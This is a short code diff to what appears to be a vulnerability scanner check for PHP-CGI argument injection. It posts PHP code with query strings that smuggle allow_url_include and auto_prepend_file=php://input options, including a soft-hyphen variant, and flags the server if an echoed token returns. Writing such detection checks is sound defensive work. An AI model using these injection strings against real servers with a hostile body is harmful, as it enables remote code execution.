@@ -20,7 +20,7 @@ fn check(ex) {
             "540", "Run PHP through php-fpm (not the CGI binary), and keep the binary out of reach of the web server's URL mapping."));
     }
     let t = kg_token();
-    let code = "<?php echo \"kg\" . \"" + t.sub_string(2) + "\"; die(); ?>";
+    let code = "<?php echo \"" + t + "\"; die(); ?>";
     for q in kg_take(["?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input", "?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input"]) {
         let r = scan.probe(ex.id, "", "", #{method: "POST", path: path + q, body: code, content_type: "application/x-www-form-urlencoded"});
         if r.body.contains(t) {
